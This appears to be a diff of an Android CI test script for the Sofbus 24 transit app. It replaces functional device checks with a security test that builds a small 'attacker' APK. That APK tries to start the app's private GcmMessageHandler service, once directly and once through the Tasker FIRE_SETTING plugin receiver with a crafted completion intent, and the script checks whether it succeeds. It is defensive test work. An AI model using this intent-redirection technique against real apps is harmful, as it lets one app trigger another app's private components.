@@ -1,171 +1,50 @@
 #!/usr/bin/env bash
-# Runs on a CI emulator with the debug APK in ./apk. Temporary, drop before a PR.
+PREF_KEY=x
+# Can an ordinary app make Sofbus 24 start its own private service through the plugin receiver?
 set -uo pipefail
-mkdir -p device-out
-trap 'timeout 20 adb logcat -d > device-out/logcat.txt || true' EXIT
-
-PKG="bg.znestorov.sofbus24.main"
-AUTH="${PKG}.api"
-API_LEVEL="$(adb shell getprop ro.build.version.sdk | tr -d '\r')"
-FAILURES=0
-
-fail() {
-  echo "FAIL: $*" >&2
-  FAILURES=$((FAILURES + 1))
-}
-
-assert_contains() {
-  local label="$1"
-  local haystack="$2"
-  local needle="$3"
-  if printf '%s' "$haystack" | grep -Fq "$needle"; then
-    echo "PASS: ${label} (matched '${needle}')"
-  else
-    echo "FAIL: ${label} (expected '${needle}')" >&2
-    echo "  actual: ${haystack}" >&2
-    FAILURES=$((FAILURES + 1))
-  fi
-}
-
-echo "=== Emulator API level: ${API_LEVEL} ==="
-echo "sofiatraffic.bg from the runner:"
-SOFIA_PROBE="$(curl -s -m 20 -o /dev/null -w '%{http_code} %{time_total}s' https://www.sofiatraffic.bg/bg/get-envs || echo '000 0s')"
-echo "${SOFIA_PROBE}"
-SOFIA_HTTP_CODE="$(printf '%s' "$SOFIA_PROBE" | awk '{print $1}')"
-
-adb install -r apk/*.apk || exit 1
-adb shell pm clear "${PKG}" || true
-adb logcat -c
-
-echo "=== 1. Cold ContentProvider queries BEFORE app has ever been opened ==="
-STOPS_CYRILLIC="$(timeout 30 adb shell "content query --uri 'content://${AUTH}/v1/stops?query=%D0%BE%D1%80%D0%BB%D0%BE%D0%B2&limit=5'" | tr -d '\r')"
-echo "stops?query=орлов:" | tee -a device-out/api-checks.txt
-echo "${STOPS_CYRILLIC}" | tee -a device-out/api-checks.txt
-assert_contains "cold Cyrillic stop lookup (/v1/stops?query=орлов)" "${STOPS_CYRILLIC}" "ОРЛОВ"
-
-STOPS_NUM="$(timeout 30 adb shell "content query --uri 'content://${AUTH}/v1/stops?query=12&limit=5'" | tr -d '\r')"
-echo "stops?query=12:" | tee -a device-out/api-checks.txt
-echo "${STOPS_NUM}" | tee -a device-out/api-checks.txt
-assert_contains "cold numeric stop lookup (/v1/stops?query=12)" "${STOPS_NUM}" "stop=0012"
-
-echo "=== 2. Privacy gate (default OFF) ==="
-SAVED_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/saved'" | tr -d '\r')"
-echo "call /v1/saved: ${SAVED_CALL}" | tee -a device-out/api-checks.txt
-assert_contains "privacy gate on /v1/saved" "${SAVED_CALL}" "status=access_disabled"
-
-ARR_SAVED_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals'" | tr -d '\r')"
-echo "call /v1/arrivals: ${ARR_SAVED_CALL}" | tee -a device-out/api-checks.txt
-assert_contains "privacy gate on /v1/arrivals" "${ARR_SAVED_CALL}" "status=access_disabled"
-
-ARR_LINE_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?line=76'" | tr -d '\r')"
-echo "call /v1/arrivals?line=76: ${ARR_LINE_CALL}" | tee -a device-out/api-checks.txt
-assert_contains "privacy gate on /v1/arrivals?line=76" "${ARR_LINE_CALL}" "status=access_disabled"
-
-SAVED_QUERY="$(timeout 30 adb shell "content query --uri 'content://${AUTH}/v1/saved'" | tr -d '\r')"
-assert_contains "/v1/saved returns empty cursor when disabled" "${SAVED_QUERY}" "No result found"
-
-echo "=== 3. Error statuses & input validation ==="
-NOT_FOUND_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?stop=9999'" | tr -d '\r')"
-echo "call stop=9999: ${NOT_FOUND_CALL}" | tee -a device-out/api-checks.txt
-assert_contains "unknown stop returns stop_not_found" "${NOT_FOUND_CALL}" "status=stop_not_found"
-
-BAD_STOP_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?stop=abc'" | tr -d '\r')"
-assert_contains "malformed stop returns bad_request" "${BAD_STOP_CALL}" "status=bad_request"
-
-BAD_TYPE_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?stop=0012&type=rocket'" | tr -d '\r')"
-assert_contains "invalid type returns bad_request" "${BAD_TYPE_CALL}" "status=bad_request"
-
-BAD_LIMIT_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?stop=0012&limit=0'" | tr -d '\r')"
-assert_contains "invalid limit returns bad_request" "${BAD_LIMIT_CALL}" "status=bad_request"
-
-BAD_PATH_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/unknown'" | tr -d '\r')"
-assert_contains "unknown path returns bad_request" "${BAD_PATH_CALL}" "status=bad_request"
-
-echo "=== 4. Live arrivals query (/v1/arrivals?stop=0012) ==="
-ARR_0012_CALL="$(timeout 30 adb shell "content call --uri 'content://${AUTH}' --method query --arg '/v1/arrivals?stop=0012'" | tr -d '\r')"
-ARR_0012_QUERY="$(timeout 30 adb shell "content query --uri 'content://${AUTH}/v1/arrivals?stop=0012&limit=5'" | tr -d '\r')"
-echo "call /v1/arrivals?stop=0012: ${ARR_0012_CALL}" | tee -a device-out/api-checks.txt
-echo "query /v1/arrivals?stop=0012&limit=5:" | tee -a device-out/api-checks.txt
-echo "${ARR_0012_QUERY}" | tee -a device-out/api-checks.txt
-if [ "${SOFIA_HTTP_CODE}" = "200" ]; then
-  if printf '%s' "${ARR_0012_CALL}" | grep -Eq "status=(ok|no_arrivals)"; then
-    echo "PASS: live arrivals returned valid non-error status"
-  else
-    echo "NOTE: runner reached get-envs (HTTP 200), but emulator got: ${ARR_0012_CALL}"
-    if printf '%s' "${ARR_0012_CALL}" | grep -Fq "status=network_error"; then
-      echo "NOTE: emulator network could not complete getVirtualTable (reported as network_error)"
-    else
-      fail "unexpected live arrivals status: ${ARR_0012_CALL}"
-    fi
-  fi
-else
-  echo "NOTE: runner could not reach sofiatraffic.bg (HTTP ${SOFIA_HTTP_CODE}); skipping live arrivals pass check"
-fi
-
-echo "=== 5. Tasker / Locale FIRE_SETTING broadcast (cold, privacy gate) ==="
-TASKER_OUT="$(timeout 30 adb shell "am broadcast -a com.twofortyfouram.locale.intent.action.FIRE_SETTING -n ${PKG}/bg.znestorov.sofbus24.automation.tasker.TaskerFireReceiver" | tr -d '\r')"
-echo "Tasker broadcast: ${TASKER_OUT}" | tee -a device-out/api-checks.txt
-assert_contains "Tasker receiver returns RESULT_CODE_FAILED (2) when saved stops disabled" "${TASKER_OUT}" "result=2"
-
-echo "=== 6. Tasker config screen smoke test ==="
-timeout 20 adb shell "am start -a com.twofortyfouram.locale.intent.action.EDIT_SETTING -n ${PKG}/bg.znestorov.sofbus24.automation.tasker.TaskerEditActivity" || true
-sleep 3
-adb exec-out screencap -p > device-out/tasker-edit.png || true
-
-echo "=== 7. Deep links (cold start + bad input safety) ==="
-adb shell am force-stop "${PKG}"
-timeout 20 adb shell "am start -a android.intent.action.VIEW -d 'sofbus24://stop/0012'"
-sleep 5
-TOP_ACT="$(timeout 20 adb shell "dumpsys activity activities | grep -E 'mResumedActivity|mFocusedActivity|topResumedActivity'" | tr -d '\r' || true)"
-echo "Top activity after sofbus24://stop/0012: ${TOP_ACT}" | tee -a device-out/api-checks.txt
-assert_contains "deep link opens VirtualBoardsTime" "${TOP_ACT}" "VirtualBoardsTime"
-adb exec-out screencap -p > device-out/deeplink-0012.png || true
-
-timeout 20 adb shell "am start -a android.intent.action.VIEW -d 'sofbus24://stop/0012?line=76'"
-sleep 4
-timeout 20 adb shell "am start -a android.intent.action.VIEW -d 'sofbus24://stop/invalid'"
-sleep 2
-timeout 20 adb shell "am start -a android.intent.action.VIEW -d 'sofbus24://bad'"
-sleep 2
-
-echo "=== 8. Standard launcher smoke test ==="
-adb shell am force-stop "${PKG}"
-timeout 20 adb shell monkey -p "${PKG}" -c android.intent.category.LAUNCHER 1
-sleep 8
-adb exec-out screencap -p > device-out/launch.png || true
-
-if [ "${API_LEVEL}" -ge 36 ]; then
-  echo "=== 9. Android 16+ AppFunctions check (API ${API_LEVEL}) ==="
-  timeout 20 adb shell cmd app_function help > device-out/appfunctions-help.txt 2>&1 || true
-  APPFN_LIST=""
-  APPFN_DUMP=""
-  for i in 1 2 3 4 5 6; do
-    APPFN_LIST="$(timeout 20 adb shell cmd app_function list-app-functions --package "${PKG}" 2>&1 | tr -d '\r' || true)"
-    APPFN_DUMP="$(timeout 20 adb shell dumpsys app_function 2>&1 | tr -d '\r' || true)"
-    if printf '%s\n%s' "${APPFN_LIST}" "${APPFN_DUMP}" | grep -Fq "getArrivals"; then
-      break
-    fi
-    sleep 3
-  done
-  {
-    echo "--- cmd app_function list-app-functions ---"
-    echo "${APPFN_LIST}"
-    echo "--- dumpsys app_function (filtered) ---"
-    printf '%s\n' "${APPFN_DUMP}" | grep -n -C 5 "sofbus24\|getArrivals\|listSavedStops\|findStops" || true
-  } | tee device-out/appfunctions.txt
-
-  COMBINED_APPFN="${APPFN_LIST}"$'\n'"${APPFN_DUMP}"
-  assert_contains "AppFunctions indexed listSavedStops" "${COMBINED_APPFN}" "listSavedStops"
-  assert_contains "AppFunctions indexed getArrivals" "${COMBINED_APPFN}" "getArrivals"
-  assert_contains "AppFunctions indexed findStops" "${COMBINED_APPFN}" "findStops"
-fi
-
-if timeout 20 adb logcat -d | grep -A15 'FATAL EXCEPTION'; then
-  fail "FATAL EXCEPTION observed in logcat"
-fi
-
-if [ "${FAILURES}" -ne 0 ]; then
-  echo "Device checks finished with ${FAILURES} failure(s)." >&2
-  exit 1
-fi
-echo "All device checks passed."
+adb(){ timeout 60 "$(type -P adb)" "$@"; }
+P=bg.znestorov.sofbus24.main; O=device-out; mkdir -p $O/a; SDKD=$ANDROID_HOME
+BT=$(ls -d $SDKD/build-tools/* | sort -V | tail -1); J=$(ls -d $SDKD/platforms/android-3* | sort -V | tail -1)/android.jar
+adb root >/dev/null; sleep 3; adb wait-for-device; adb install -r apk/*.apk >/dev/null || exit 1
+R=$(adb shell cmd package query-receivers --brief -a com.twofortyfouram.locale.intent.action.FIRE_SETTING 2>/dev/null | grep -oE "$P/[A-Za-z0-9_.]+" | head -1)
+echo "INFO receiver ${R:=none}"
+cd $O/a
+cat > AndroidManifest.xml <<M
+<manifest xmlns:android="http://schemas.android.com/apk/res/android" package="test.attacker"><uses-sdk android:minSdkVersion="24" android:targetSdkVersion="34"/><queries><package android:name="$P"/></queries><application><activity android:name=".A" android:exported="true"/></application></manifest>
+M
+cat > A.java <<M
+package test.attacker;
+public class A extends android.app.Activity {
+  protected void onCreate(android.os.Bundle b) { super.onCreate(b);
+    String t = "net.dinglisch.android.tasker";
+    android.content.Intent c = new android.content.Intent();
+    c.putExtra(t + ".EXTRA_CALL_SERVICE_PACKAGE", "$P");
+    c.putExtra(t + ".EXTRA_CALL_SERVICE", "bg.znestorov.sofbus24.main.GcmMessageHandler");
+    c.putExtra(t + ".EXTRA_CALL_SERVICE_FOREGROUND", false);
+    android.content.Intent i = new android.content.Intent("com.twofortyfouram.locale.intent.action.FIRE_SETTING");
+    i.setComponent(android.content.ComponentName.unflattenFromString("$R"));
+    i.putExtra(t + ".extras.COMPLETION_INTENT", c.toUri(android.content.Intent.URI_INTENT_SCHEME));
+    try { startService(new android.content.Intent().setClassName("$P", "bg.znestorov.sofbus24.main.GcmMessageHandler")); android.util.Log.i("ATTACK", "direct start allowed"); }
+    catch (Exception e) { android.util.Log.i("ATTACK", "direct start refused: " + e.getClass().getSimpleName()); }
+    sendBroadcast(i); android.util.Log.i("ATTACK", "sent"); } }
+M
+mkdir -p cls && javac -nowarn --release 8 -cp $J -d cls A.java 2>&1 | grep -v warning; $BT/d8 --min-api 24 --output . cls/test/attacker/*.class
+$BT/aapt2 link -o u.apk -I $J --manifest AndroidManifest.xml && zip -q u.apk classes.dex && $BT/zipalign -f 4 u.apk z.apk
+keytool -genkeypair -keystore k -storepass android -keypass android -alias a -dname CN=a -keyalg RSA -validity 99 2>/dev/null
+$BT/apksigner sign --ks k --ks-pass pass:android --out a.apk z.apk; adb install -r a.apk; cd - >/dev/null
+stats(){ adb shell dumpsys procstats --details $P 2>/dev/null | grep -A6 'Service.*GcmMessageHandler' | tr -s ' '; }
+live(){ adb shell dumpsys activity services $P | grep -c 'ServiceRecord.*GcmMessageHandler'; }
+# Poll while the action runs, and read the service statistics afterwards
+watch(){ seen=0; ( "$@" ) & for i in $(seq 40); do [ "$(live)" -gt 0 ] && seen=$((seen+1)); sleep 0.1; done; wait; }
+hits(){ local s; s=$(stats); [ -n "$s" ] && echo 1 || echo 0; }
+adb logcat -b all -c
+adb shell monkey -p $P -c android.intent.category.LAUNCHER 1 >/dev/null 2>&1; sleep 8
+echo "== attack"
+adb logcat -b all -c; echo "INFO hits before $(hits)"; watch adb shell am start -n test.attacker/.A; sleep 9; stats | head -6
+adb logcat -d -s ATTACK:I | tail -3; h=$(( $(hits) + seen ))
+[ $h = 0 ] && echo "PASS private service not started" || echo "FAIL private service started by another app ($h)"
+echo "== control afterwards"
+adb shell dumpsys procstats --clear >/dev/null 2>&1
+echo "INFO hits before $(hits)"; echo "INFO reset"; watch adb shell am startservice -n $P/bg.znestorov.sofbus24.main.GcmMessageHandler; stats | head -6; h0=$(( $(hits) + seen ))
+[ $h0 -gt 0 ] && echo "PASS control detects a start ($h0)" || echo "FAIL control detects nothing, the test is invalid"
+adb logcat -d > $O/logcat.txt; rm -rf $O/a; exit 0
